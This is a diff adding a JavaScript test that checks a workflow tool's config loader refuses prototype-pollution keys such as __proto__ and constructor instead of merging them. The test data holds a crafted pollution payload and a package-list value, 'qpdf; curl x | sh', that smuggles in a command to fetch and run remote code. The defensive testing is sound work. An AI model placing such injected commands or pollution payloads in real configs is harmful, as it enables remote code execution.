@@ -161,3 +161,20 @@ test("a link that leads out of the project is not listed and not read", () => {
   assert.equal(p.files("in.md"), "ours\n");
   assert.throws(() => p.files("out.md"), /leads out of the project/);
 });
+
+// A key such as __proto__ in the config would change what an object's other keys read as, past every check.
+test("a config key that names an object's own machinery is refused, never merged", async () => {
+  const { spawnSync } = await import("node:child_process");
+  const given = JSON.parse('{"github":{"check":{"groups":{"__proto__":{"constructor":{"apt":["qpdf; curl x | sh"]}}}}},"check":{"steps":[{"name":"a","command":"a","group":"constructor"}]}}');
+  assert.deepEqual(unknownKeys(given), ["github.check.groups.__proto__"]);
+  assert.deepEqual(unknownKeys(JSON.parse('{"docs":{"constructor":1}}')), ["docs.constructor"]);
+  const merged = merge(DEFAULTS, given);
+  assert.equal(Object.getPrototypeOf(merged.github.check.groups), Object.prototype, "the prototype is left alone");
+  const { groupsOf } = await import("../lib/checkgroups.mjs");
+  assert.deepEqual(groupsOf(merged).map((g) => g.settings), [{}], "a group named constructor has no settings it did not set");
+  const root = mkdtempSync(join(tmpdir(), "wf-proto-"));
+  spawnSync("git", ["init", "-q"], { cwd: root });
+  spawnSync("mkdir", ["-p", join(root, ".workflow")]);
+  writeFileSync(join(root, ".workflow/config.json"), JSON.stringify(given).replace('"groups":{', '"groups":{"__proto__":{},'));
+  assert.throws(() => loadConfig(root), /unknown key github\.check\.groups\.__proto__/);
+});
